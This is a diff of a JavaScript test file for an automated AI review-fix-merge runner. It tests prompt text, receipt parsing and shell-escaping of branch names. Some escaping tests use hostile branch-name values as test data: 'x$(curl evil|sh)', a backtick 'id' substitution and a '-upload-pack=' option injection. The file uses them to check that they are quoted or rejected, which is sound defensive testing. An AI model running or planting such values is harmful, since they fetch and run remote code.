@@ -34,6 +34,7 @@ const {
   normalizeAuto,
   parseVerdict,
   readAuto,
+  redactGitError,
   repeatedKeys,
   repeatedThemes,
   themeOf,
@@ -242,7 +243,7 @@ check("工作区模式没记下起点 sha 时保持原样（不猜）", () => {
 // ---------------------------------------------------------------- 回执解析
 
 check("回执：json 围栏里那份", () => {
-  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","line":3,"verdict":"fixed","why":"改了"}],"note":"都修了"}\n```\n完事';
+  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","line":3,"verdict":"fixed","why":"改了"}],"note":"都修了"}\n```';
   const out = parseVerdict(text);
   assert.equal(out.ok, true);
   assert.equal(out.verdicts.length, 1);
@@ -251,8 +252,35 @@ check("回执：json 围栏里那份", () => {
   assert.equal(out.note, "都修了");
 });
 
-check("回执：没有围栏、混在自然语言里也能捞出来", () => {
+check("回执：多个围栏时取最后一个能解析的（与页面同一口径）", () => {
+  const text = [
+    "先贴一下格式示例：",
+    "```json",
+    '{"verdicts":[{"path":"a.ts","verdict":"fixed"}]}',
+    "```",
+    "真正这一轮的结果在下面：",
+    "```json",
+    '{"verdicts":[{"path":"b.ts","verdict":"false-positive"}],"note":"最后一份"}',
+    "```",
+  ].join("\n");
+  const out = parseVerdict(text);
+  assert.equal(out.ok, true);
+  assert.equal(out.note, "最后一份");
+  assert.equal(out.verdicts[0].path, "b.ts");
+});
+
+check("回执：围栏后面还有话就不认（与页面同一口径，也不当裸 JSON 再捞回来）", () => {
+  const text = '改了。\n```json\n{"verdicts":[{"path":"a.ts","verdict":"fixed"}]}\n```\n完事';
+  assert.equal(parseVerdict(text).ok, false);
+});
+
+check("回执：裸回执后面还连着话就不认（与页面同一口径，免得页面摊原文）", () => {
   const out = parseVerdict('我处理完了。结果如下：{"verdicts":[{"path":"b.ts","verdict":"false-positive","reason":"不是问题"}]} 就这样。');
+  assert.equal(out.ok, false);
+});
+
+check("回执：裸回执顶到结尾仍然捞得出（含宽松写法）", () => {
+  const out = parseVerdict('我处理完了。结果如下：{"verdicts":[{"path":"b.ts","verdict":"false-positive","reason":"不是问题"}]}');
   assert.equal(out.ok, true);
   assert.equal(out.verdicts[0].verdict, "false-positive");
   assert.equal(out.verdicts[0].why, "不是问题");
@@ -338,6 +366,16 @@ check("修复提示词：第一行带折卡标记与轮次标题", () => {
   assert.match(text, /"verdicts"/);
   assert.match(text, /fix\(review\)/);
   assert.match(text, /PR #747/);
+  // 回执不再要求「整条只输出 JSON」：先写 2–4 行人话小结，JSON 放进 ```json 围栏。
+  // 页面靠围栏把回执折成一张卡（web/src/receipt.ts），纯 JSON 的回复以前会整块摊在对话里。
+  assert.match(text, /2–4 行中文小结/);
+  // 小结是铺在对话里的正文，语言跟 `config.lang` 走（en/ja 用户不该被塞一段中文）。
+  assert.match(fixPrompt({ round: 1, findings: [], config: cfg({ lang: "en" }), where: "" }), /2–4 行英文小结/);
+  assert.match(fixPrompt({ round: 1, findings: [], config: cfg({ lang: "ja" }), where: "" }), /2–4 行日文小结/);
+  assert.match(text, /最后一段/);
+  // 行内不再提围栏，这里钉的是示例围栏那一行（缩进 + ```json 独占一行）
+  assert.match(text, /\n[ \t]+```json\n/);
+  assert.doesNotMatch(text, /只输出一个 JSON/);
 });
 
 check("修复提示词：源码里自带 ``` 时换个更长的围栏（不然跑出代码块变成指令）", () => {
@@ -366,11 +404,105 @@ check("修复提示词：源码里自带 ``` 时换个更长的围栏（不然�
   assert.equal(lines[fenceAt[fenceAt.length - 1]], "   ````", "闭围栏");
 });
 
-check("合并提示词：只让它合并、别顺手干别的", () => {
-  const text = mergePrompt({ pr: 747, rounds: 4, models: "A / B" });
-  assert.match(text, /gh pr merge 747 --merge/);
-  assert.match(text, /不要拉本地 main/);
+const mergeArgs = (over = {}) => ({
+  pr: 747,
+  rounds: 4,
+  models: "A / B",
+  cwd: "/repo-wt/feat/x",
+  branch: "feat/x",
+  repo: "/repo",
+  created: true,
+  ...over,
+});
+
+check("合并提示词：先解冲突、跑检查、合完删本次新建的检出", () => {
+  const text = mergePrompt(mergeArgs());
   assert.ok(text.startsWith(AUTO_MARK));
+  assert.match(text, /gh pr merge 747 --merge/);
+  // gh 2.100 的 `pr view --json` 没有 `merged` 这个字段（只有 state / mergedAt），写错会让会话第一步就报错。
+  assert.match(text, /--json state,mergeable,isDraft,baseRefName/);
+  assert.match(text, /--json state -q \.state/);
+  assert.doesNotMatch(text, /--json merged/);
+  assert.match(text, /git -C '.*' merge origin\//);
+  // 冲突后索引里是 unmerged，不 add 直接 commit 会被 git 拒；顺序也栓死：add → commit → push。
+  assert.match(text, /git -C '.*' add -A/);
+  assert.ok(
+    text.indexOf(" add -A") < text.indexOf("commit --no-edit") && text.indexOf("commit --no-edit") < text.indexOf("push origin '"),
+    "先 add、再 commit、最后 push",
+  );
+  assert.match(text, /git -C '.*' push origin 'feat\/x'/);
+  assert.match(text, /gh pr checks 747 --watch/, "推过代码要等新一轮 checks 跑完再合");
+  // 不 cd 进去：shell cwd 不保证跨调用保留，cd 进别处会把 base 合进别的检出。
+  assert.match(text, /不要 `cd` 进去/);
+  // 没有 CI 的仓库不能只靠“没 checks 就算过”：本地检查至少真跑过一项，否则不许自动合。
+  assert.match(text, /至少真跑过一项/);
+  assert.match(text, /没有任何可跑的检查/);
+  assert.match(text, /pwd -P/);
+  assert.doesNotMatch(text, /`cd "\/repo-wt\/feat\/x"`/);
+  assert.match(text, /不要拉本地 main/);
+});
+
+check("合并提示词：仓库里有删除脚本就点名用它，没有就停下不删（不用裸 git worktree remove）", () => {
+  // 不能拿 "/repo" 当反例：Windows 上它解析到当前盘符根，机器上正好有那个目录时用例会无故变红。
+  const bareRepo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-bare-"));
+  const repo = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-repo-"));
+  try {
+    const bare = mergePrompt(mergeArgs({ repo: bareRepo }));
+    assert.match(bare, /没有 tools\/worktree-remove\.mjs/);
+    // AGENTS.md：删 worktree 一律走脚本，裸 `git worktree remove` 会顺着合链接删主检出。
+    assert.doesNotMatch(bare, /再 `git worktree remove/);
+    assert.match(bare, /不要用裸 `git worktree remove`/);
+    assert.match(bare, /停下报告/);
+    fs.mkdirSync(path.join(repo, "tools"));
+    fs.writeFileSync(path.join(repo, "tools", "worktree-remove.mjs"), "");
+    const text = mergePrompt(mergeArgs({ repo }));
+    assert.match(text, /node '.*worktree-remove\.mjs'/, "有脚本时用 node 跑它");
+    assert.doesNotMatch(text, /git worktree remove/);
+    // `repo` 写成相对路径时，点名的那条命令必须已拼成绝对路径：命令是 AI 在**它自己的** cwd 里执行的，
+    // 相对路径会指到别处去（而且 hasTool 的判断也跟着桥进程的 cwd 跑）。
+    const parent = fs.mkdtempSync(path.join(os.tmpdir(), "pi-web-auto-rel-"));
+    const prevCwd = process.cwd();
+    try {
+      fs.mkdirSync(path.join(parent, "co", "tools"), { recursive: true });
+      fs.writeFileSync(path.join(parent, "co", "tools", "worktree-remove.mjs"), "");
+      process.chdir(parent);
+      const rel = mergePrompt(mergeArgs({ repo: "co" }));
+      assert.match(rel, /node '.*[\\/]co[\\/]tools[\\/]worktree-remove\.mjs'/, "相对 repo 也要拼成绝对路径");
+    } finally {
+      process.chdir(prevCwd);
+      fs.rmSync(parent, { recursive: true, force: true });
+    }
+  } finally {
+    fs.rmSync(bareRepo, { recursive: true, force: true });
+    fs.rmSync(repo, { recursive: true, force: true });
+  }
+});
+
+check("合并提示词：分支名与路径进命令前先转义，危险分支名不拼命令", () => {
+  const weird = mergePrompt(mergeArgs({ cwd: "/repo-wt/it's wt" }));
+  assert.match(weird, /git -C '\/repo-wt\/it'\\''s wt'/, "单引号包裹并把单引号转义");
+  // `$()`、反引号在 git 分支名里是合法的，靠转义挡住：进命令时必须在单引号里。
+  const evil = mergePrompt(mergeArgs({ branch: "x$(curl evil|sh)" }));
+  assert.match(evil, /push origin 'x\$\(curl evil\|sh\)'/);
+  assert.doesNotMatch(evil, /push origin x\$/);
+  const backtick = mergePrompt(mergeArgs({ branch: "x`id`" }));
+  assert.match(backtick, /push origin 'x`id`'/);
+  const dash = mergePrompt(mergeArgs({ branch: "-upload-pack=/x" }));
+  assert.doesNotMatch(dash, /push origin/, "开头是 - 会被 git 当选项，不拼命令直接停");
+  assert.match(dash, /停下报告/);
+  // 合法的非 ASCII / 特殊字符分支名不能被当成危险名字拦掉（否则自动合并对它们永久失效）。
+  for (const name of ["feat/修复", "release@2", "_wip", "feat/a+b", "feat/50%"]) {
+    const t = mergePrompt(mergeArgs({ branch: name }));
+    assert.match(t, /push origin '/, `合法分支名 ${name} 应当能合`);
+  }
+  // 分支名不合法时，本次新建的检出仍然要有第 6 步（能不能真删取决于仓库里有没有脚本）。
+  assert.match(dash, /删掉本次自动评审新建的那份检出/, "坏分支名下也要给出第 6 步");
+});
+
+check("合并提示词：检出不是本次新建的就明确不许删", () => {
+  const text = mergePrompt(mergeArgs({ created: false }));
+  assert.match(text, /不要删/);
+  assert.doesNotMatch(text, /worktree-remove/);
 });
 
 check("whereOf 四种范围各说各的", () => {
@@ -392,6 +524,7 @@ check("旧状态 / 半截写入补齐成现在的形状", () => {
   const s = normalizeAuto({ session: "s1", config: { mode: "nonsense", maxRounds: 1 }, rounds: [{ n: 1, status: "weird" }] });
   assert.equal(s.config.mode, "workspace");
   assert.equal(s.config.maxRounds, 10);
+  assert.equal(s.config.created, false, "老状态没有这个字段：当成「不是本次新建」，不删检出");
   assert.equal(s.rounds[0].status, "running");
   assert.equal(s.status, "paused");
   assert.equal(s.merge.state, "waiting");
@@ -449,6 +582,20 @@ const flush = async (times = 12) => {
   for (let i = 0; i < times; i++) await new Promise((r) => setImmediate(r));
 };
 
+/** 真等一会儿（`flush` 只轮 setImmediate，`setTimeout(fn, 0)` 被夹到 1ms，等不到）。 */
+const settle = (ms = 20) => new Promise((r) => setTimeout(r, ms));
+
+/**
+ * 造 runner，默认**不重试**（`pushRetryMs = []` = 只试一次）。
+ *
+ * 生产默认 `[1200, 2800]`（读远端失败最多试 3 次）；单测里真要量重试就传第二参。
+ */
+function mkRunner(host, pushRetryMs = []) {
+  const runner = new AutoRunner(host);
+  runner.pushRetryMs = pushRetryMs;
+  return runner;
+}
+
 function makeHost(over = {}) {
   const host = {
     runs: [],
@@ -456,6 +603,7 @@ function makeHost(over = {}) {
     findingsByRun: new Map(),
     coverageByRun: new Map(),
     prompts: [],
+    logs: [],
     grants: [],
     finished: [],
     cancelled: [],
@@ -508,7 +656,7 @@ function makeHost(over = {}) {
     },
     async remoteHead() {
       // 默认：远端已经指到「修完的那个提交」上（= agent 推过了）。
-      return this.state.head;
+      return { sha: this.state.head, error: "" };
     },
     async prChecks() {
       return { ok: true, note: "" };
@@ -523,13 +671,15 @@ function makeHost(over = {}) {
       this.finished.push({ status: state.status, text, marks });
     },
     emit() {},
-    log() {},
+    log(msg) {
+      this.logs.push(String(msg));
+    },
     ...over,
   };
   return host;
 }
 
-/** 这一轮还在跑的两条 run（D470 并行时是两条）。 */
+/** 这一轮还在跑的两条 run（D477 并行时是两条）。 */
 function pendingRuns(host) {
   return host.runs.filter((r) => !host.progressMap.has(r.runId));
 }
@@ -602,7 +752,7 @@ const S = "sess-1";
 
 await checkAsync("状态机：两家同评 → 有意见就修一次 → 同评干净 → 签收（2 轮）", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   const out = runner.start({ session: S, config: cfg({ mode: "pr", pr: 747 }) });
   assert.equal(out.ok, true);
   await reviewRound(runner, host, ["k1"]); // #1 两家并行，各自都挑出同一条
@@ -739,7 +889,7 @@ await checkAsync("状态机：一家漏了、另一家评过 → 不算漏报", 
 
 await checkAsync("状态机：误报签收（什么都没改 + 回执全判误报）", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -756,7 +906,7 @@ await checkAsync("状态机：误报签收（什么都没改 + 回执全判误�
 
 await checkAsync("状态机：没回执 + 没改动 = 停下来问人（不能当签收）", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -771,7 +921,7 @@ await checkAsync("状态机：没回执 + 没改动 = 停下来问人（不能�
 
 await checkAsync("状态机：回执说「修了」但什么都没改，也算没证据", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -784,7 +934,7 @@ await checkAsync("状态机：回执说「修了」但什么都没改，也算�
 
 await checkAsync("状态机：改了没提交 → 提醒一次 → 还不提交就暂停", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -807,7 +957,7 @@ await checkAsync("状态机：改了没提交 → 提醒一次 → 还不提交�
 
 await checkAsync("状态机：轮数上限熔断", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5, maxRounds: 2 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.head = "s1";
@@ -823,7 +973,7 @@ await checkAsync("状态机：轮数上限熔断", async () => {
 
 await checkAsync("状态机：同一个 key 连续两轮还在 → 原地打转", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.head = "s1";
@@ -853,7 +1003,7 @@ await checkAsync("状态机：非阻塞意见连着两轮还在，不算原地�
 
 await checkAsync("停止：已经签收 / 已合并的，点停止不改写结论", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, []);
   await reviewRound(runner, host, []);
@@ -867,7 +1017,7 @@ await checkAsync("停止：已经签收 / 已合并的，点停止不改写结�
 
 await checkAsync("停止：评审在跑时立即 cancel 并收成 stopped", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   runner.stop(S);
@@ -877,7 +1027,7 @@ await checkAsync("停止：评审在跑时立即 cancel 并收成 stopped", asyn
 
 await checkAsync("停止：修复轮跑着时等它跑完再停", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = true;
@@ -894,11 +1044,11 @@ await checkAsync("停止落在收尾途中（核对远端的时候）：修完�
   const host = makeHost({
     async remoteHead() {
       return new Promise((resolve) => {
-        release = () => resolve("s1");
+        release = () => resolve({ sha: "s1", error: "" });
       });
     },
   });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]); // #1 A 有意见 → 等修
   assert.equal(runner.get(S).wait, "fix");
@@ -916,8 +1066,8 @@ await checkAsync("停止落在收尾途中（核对远端的时候）：修完�
 });
 
 await checkAsync("推送归会话：agent 没推（远端还停在上一轮）→ 暂停 push-failed，说清两头", async () => {
-  const host = makeHost({ async remoteHead() { return "s0"; } });
-  const runner = new AutoRunner(host);
+  const host = makeHost({ async remoteHead() { return { sha: "s0", error: "" }; } });
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -934,7 +1084,7 @@ await checkAsync("推送归会话：agent 没推（远端还停在上一轮）�
 
 await checkAsync("推送归会话：远端指到本轮提交 → 记为已推，开下一轮", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -969,7 +1119,7 @@ check("修复提示词：点名在哪份检出里改、让 agent 自己推（不
 
 await checkAsync("跳过：这一轮标 skipped、不产生签收", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   failPending(host);
@@ -987,7 +1137,7 @@ await checkAsync("跳过：这一轮标 skipped、不产生签收", async () => 
 
 await checkAsync("继续：从暂停处重跑被打断的这一轮", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   failPending(host);
@@ -1004,7 +1154,7 @@ await checkAsync("继续：从暂停处重跑被打断的这一轮", async () =>
 
 await checkAsync("自动合并：签收后先查 checks，再让它合、最后核一遍", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, autoMerge: true }) });
   await reviewRound(runner, host, []);
   const st = runner.get(S);
@@ -1028,7 +1178,7 @@ await checkAsync("自动合并：签收后先查 checks，再让它合、最后�
 
 await checkAsync("自动合并：checks 不绿就暂停，不硬合", async () => {
   const host = makeHost({ prChecks: async () => ({ ok: false, note: "1 个 check 失败" }) });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, autoMerge: true }) });
   await reviewRound(runner, host, []);
   await reviewRound(runner, host, []);
@@ -1041,7 +1191,7 @@ await checkAsync("自动合并：checks 不绿就暂停，不硬合", async () =
 
 await checkAsync("会话没了（名册里都没有）：暂停，而不是自己往下跑", async () => {
   const host = makeHost({ session: () => null, known: () => false });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   runner.tick();
@@ -1057,7 +1207,7 @@ await checkAsync("换脑接回：会话对象还没被认领（名册里有）�
     session: () => (claimed ? { running: () => false, prompt: async () => {}, lastReply: () => ({ text: "", error: "" }) } : null),
     known: () => true, // 但名册里有它
   });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   runner.tick();
@@ -1077,14 +1227,14 @@ await checkAsync("接回时名册里有、会话对象还没有：resume() 不�
   const state = normalizeAuto({ session: S, status: "running", wait: "review", cur: 1, rounds: [{ n: 1, status: "running", runId: "r1" }], config: cfg({ mode: "pr", pr: 5 }) });
   writeAuto(state);
   const host = makeHost({ session: () => null, known: () => true });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   assert.equal(runner.resume(), 1, "接回来了（以前这里就是 0：session() 是 null 当场判死）");
   assert.equal(runner.get(S).status, "running");
 });
 
 await checkAsync("接管：停成「已暂停」（不是 stopped），继续能接着跑", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   const out = runner.handOver(S);
@@ -1106,7 +1256,7 @@ await checkAsync("自动合并：合并那句话是在授权还在的时候发�
     grantedAtPrompt = host.grants.at(-1);
     return prompt(text);
   };
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, autoMerge: true }) });
   await reviewRound(runner, host, []);
   await reviewRound(runner, host, []);
@@ -1117,7 +1267,7 @@ await checkAsync("自动合并：合并那句话是在授权还在的时候发�
 
 await checkAsync("继续时找不到那一轮的意见：暂停并收回授权（别留着一张许可）", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, autoMerge: true }) });
   await reviewRound(runner, host, ["k1"]);
   // 先走到「暂停且 wait 仍是 fix」：这一轮既没提交也没回执 → no-evidence
@@ -1147,7 +1297,7 @@ await checkAsync("起评审的过程中按停：那条 run 要被取消（否则
       });
     },
   });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush(2); // beginReview 卡在 start 上
   runner.stop(S);
@@ -1161,7 +1311,7 @@ await checkAsync("起评审的过程中按停：那条 run 要被取消（否则
 await checkAsync("合并确认没生效之后的「继续」：重走一遍合并，不是空转", async () => {
   let merged = false;
   const host = makeHost({ prState: async () => ({ merged, note: merged ? "" : "PR 还是 OPEN 状态：合并那句话没有生效" }) });
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, autoMerge: true }) });
   await reviewRound(runner, host, []);
   await reviewRound(runner, host, []);
@@ -1188,7 +1338,7 @@ await checkAsync("合并确认没生效之后的「继续」：重走一遍合�
 
 await checkAsync("接管「等合并」再来继续：不重发合并提示词", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, autoMerge: true }) });
   await reviewRound(runner, host, []);
   await reviewRound(runner, host, []);
@@ -1212,7 +1362,7 @@ await checkAsync("接管「等合并」再来继续：不重发合并提示词",
 await checkAsync("修复轮没有 fix 记录时按「停止」：当场收成 stopped，不空转", async () => {
   // 路径：continue 把 round.fix 清空 → injectFix 的 prompt 抛错 → 暂停；此后按停。
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -1230,7 +1380,7 @@ await checkAsync("修复轮没有 fix 记录时按「停止」：当场收成 st
 
 await checkAsync("接回一条 stopping 的修复轮但没有 fix 记录：tick 也要把它收掉", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   const state = normalizeAuto({
     session: S,
     status: "running",
@@ -1250,7 +1400,7 @@ await checkAsync("接回一条 stopping 的修复轮但没有 fix 记录：tick 
 
 await checkAsync("接管落在修复轮：那一轮作废（skipped），不在时间线上留成「有意见但没修」", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   assert.equal(runner.get(S).wait, "fix");
@@ -1264,7 +1414,7 @@ await checkAsync("接管落在修复轮：那一轮作废（skipped），不在�
 
 await checkAsync("提交了一部分、工作区还脏：不推半成品、不开下一轮，先提醒把剩下的也提交", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -1281,7 +1431,7 @@ await checkAsync("提交了一部分、工作区还脏：不推半成品、不�
 
 await checkAsync("会话还在改代码时按「跳过」：不跳（评半成品 + 叠一条修复指令都要避免）", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = true; // agent 正在改
@@ -1295,7 +1445,7 @@ await checkAsync("轮数上限：开新轮之前也查，不会多跑一轮", as
   // 两轮都干净、但 sha 不同（第 1 轮评完 HEAD 才变）→ 不签收；到上限了也不许开第三轮。
   // 直接造盘上状态：这种时序靠 reviewRound 的夹具凑不出来（第 2 轮是在第 1 轮收尾里同步起的）。
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   const state = normalizeAuto({
     session: S,
     status: "running",
@@ -1318,7 +1468,7 @@ await checkAsync("轮数上限：开新轮之前也查，不会多跑一轮", as
 
 await checkAsync("修复那一轮记下真实提交标题（不是页面自己按模板拼的）", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = false;
@@ -1363,7 +1513,7 @@ check("老记录迁移：父状态 stopped/failed 的悬挂 running 轮次按父
 
 await checkAsync("停止评审：当前轮落成 stopped，不再挂在 running 上", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   runner.stop(S);
@@ -1377,7 +1527,7 @@ await checkAsync("停止评审：当前轮落成 stopped，不再挂在 running 
 
 await checkAsync("停止修复：等它改完再收，轮次原状态保留", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]);
   host.state.running = true;
@@ -1393,7 +1543,7 @@ await checkAsync("停止修复：等它改完再收，轮次原状态保留", as
 
 await checkAsync("失败原因：进度里的 errorCode / error 落进轮次", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   failPending(host, { errorCode: "child_failed", error: "worker 挂了" });
@@ -1406,7 +1556,7 @@ await checkAsync("失败原因：进度里的 errorCode / error 落进轮次", a
 
 await checkAsync("运行中改后续轮次：改 config 不动已开始的轮次，重跑用轮次固化的模型", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5, maxRounds: 10 }) });
   await flush();
   const st = runner.get(S);
@@ -1504,7 +1654,7 @@ await checkAsync("两家引的原文不同、行号挨着：同一处并成一�
 
 await checkAsync("运行中改轮数：夹到当前轮，不能把上限改到历史里", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush(); // cur=1
   assert.equal(runner.update(S, { maxRounds: 1 }).state.config.maxRounds, 2);
@@ -1513,7 +1663,7 @@ await checkAsync("运行中改轮数：夹到当前轮，不能把上限改到�
 
 await checkAsync("2 倍水位：当前轮跑完再暂停，不取消当前轮", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await flush();
   assert.deepEqual([...runner.runningSessions()], [S]);
@@ -1543,7 +1693,7 @@ await checkAsync("2 倍水位：当前轮跑完再暂停，不取消当前轮", 
 
 await checkAsync("2 倍水位落在签收那一轮：继续去合并，不再开一轮", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5, autoMerge: true, maxRounds: 2 }) });
   await flush(); // 第 1 轮：两家同评
   assert.equal(runner.pauseForMemory(), 1);
@@ -1563,7 +1713,7 @@ await checkAsync("2 倍水位落在签收那一轮：继续去合并，不再开
 
 await checkAsync("2 倍水位落在没提交的修复轮：继续重走这一轮", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   runner.start({ session: S, config: cfg({ mode: "pr", pr: 5 }) });
   await reviewRound(runner, host, ["k1"]); // 有意见 → 发修复提示词
   host.state.running = false;
@@ -1585,7 +1735,7 @@ await checkAsync("2 倍水位落在没提交的修复轮：继续重走这一轮
 
 await checkAsync("停止与轮数上限同时发生：停止优先", async () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   const state = normalizeAuto({
     session: S,
     status: "running",
@@ -1618,8 +1768,8 @@ check("checks 闸：有一条不是 success 就不过，并把名字说出来", 
   assert.equal(checksGate([{ name: "build", state: "pending" }], true).ok, false);
 });
 
-check("checks 闸：mergeable === false 直接不过；null（还在算）不预判", () => {
-  assert.equal(checksGate([], false).ok, false);
+check("checks 闸：有冲突也放行（交给合并那一步去解），checks 红仍挡", () => {
+  assert.equal(checksGate([], false).ok, true, "D470：冲突由合并提示词先解再合");
   assert.equal(checksGate([], null).ok, true, "null 是 GitHub 还没算完，交给真合并那一步去报错");
   assert.equal(checksGate([], true).ok, true);
 });
@@ -1638,11 +1788,285 @@ check("合并结果：merged / MERGED 才算合上，CLOSED 不算", () => {
 
 check("开跑前两个模型都要选（A 空着到不了第一轮就该拒）", () => {
   const host = makeHost();
-  const runner = new AutoRunner(host);
+  const runner = mkRunner(host);
   const out = runner.start({ session: S, config: cfg({ mode: "pr", pr: 747, models: { a: { provider: "p", model: "", label: "A" }, b: { provider: "p", model: "b", label: "B" } } }) });
   assert.equal(out.ok, false);
   assert.equal(out.code, "no_model");
   assert.equal(host.runs.length, 0);
+});
+
+check("回执：why 里引用代码围栏也能解析（转义换行不构成围栏，闭合取最后一个）", () => {
